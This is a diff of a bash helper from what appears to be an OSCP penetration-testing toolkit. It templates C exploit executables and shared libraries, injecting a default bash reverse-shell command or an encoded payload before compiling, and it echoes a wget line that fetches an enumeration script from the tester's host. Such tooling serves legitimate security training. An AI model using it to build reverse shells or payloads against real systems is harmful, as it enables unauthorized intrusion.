@@ -4,7 +4,8 @@ SCRIPTDIR=$(dirname "${BASH_SOURCE[0]}")
 source $SCRIPTDIR/general.sh
 # shellcheck source=~/oscp/scripts/common/linux_cve.sh
 source $SCRIPTDIR/linux_cve.sh
-
+# shellcheck source=~/oscp/scripts/common/supply_chain.sh
+source $SCRIPTDIR/supply_chain.sh
 linux_esclation_strategy() {
     echo 'Linux Manual Enumeration'
     echo "wget http://$http_ip:$http_port/linux_auto.sh"
@@ -100,13 +101,31 @@ create_linux_exploits_generic() {
         echo "Exploit output found, no need to recompile"
     else
         cp "$SCRIPTDIR/../c/$linux_c_file_name" .
-        if [[ -z $cmd ]]; then
-            cmd=$(get_bash_reverse_shell)
-            echo "cmd is not set, using default: $cmd"
+        if [[ ! -z $compile_additional_files ]]; then
+            for file in $compile_additional_files; do
+                cp "$SCRIPTDIR/../c/$file" .
+            done
         fi
-        local command=$(echo "$cmd" | sed 's/"/\\"/g')
-        command=$(escape_sed "$command")
-        sed -E -i 's/\{command\}/'"$command"'/g' $linux_c_file_name
+        if [[ -z $exploit_type ]]; then
+            exploit_type="command"
+        fi
+        if [[ ! -z $exploit_type ]] && [[ $exploit_type == "command" ]]; then
+            if [[ -z $cmd ]]; then
+                cmd=$(get_bash_reverse_shell)
+                echo "cmd is not set, using default: $cmd"
+            fi
+            local command=$(echo "$cmd" | sed 's/"/\\"/g')
+            command=$(escape_sed "$command")
+            sed -E -i 's/\{command\}/'"$command"'/g' $linux_c_file_name
+        elif [[ ! -z $exploit_type ]] && [[ $exploit_type == "payload" ]]; then
+            if [[ -z $encoded_payload_output ]]; then
+                echo "payload is not set"
+                return 1
+            fi
+            local payload=$(cat $encoded_payload_output)
+            payload=$(escape_sed "$payload")
+            sed -i -E 's/\{payload\}/'"$payload"'/g' $linux_c_file_name            
+        fi
         if [[ ! -f Makefile ]] || ! grep $exploit_output Makefile; then
             echo "Creating Makefile"
             echo "all:" > Makefile
@@ -139,9 +158,9 @@ create_linux_executable() {
     echo "Creating Linux executable..."
     exploit_dir="exploit_executable"
     linux_c_file_name="run_linux.c"
-    compile_command="gcc -o run_linux $linux_c_file_name"
-    compile_exploit=true
     exploit_output="run_linux"
+    compile_command="gcc -o $exploit_output $linux_c_file_name"
+    compile_exploit=true
     create_linux_exploits_generic
 }
 
@@ -149,9 +168,9 @@ create_linux_shared_library() {
     echo "Creating Linux shared library..."
     exploit_dir="exploit_shared"
     linux_c_file_name="run_linux_so.c"
-    compile_command="gcc -shared -fPIC -o librun_linux.so $linux_c_file_name"
-    compile_exploit=true
     exploit_output="librun_linux.so"
+    compile_command="gcc -shared -fPIC -o $exploit_output $linux_c_file_name"
+    compile_exploit=true
     create_linux_exploits_generic
 }
 
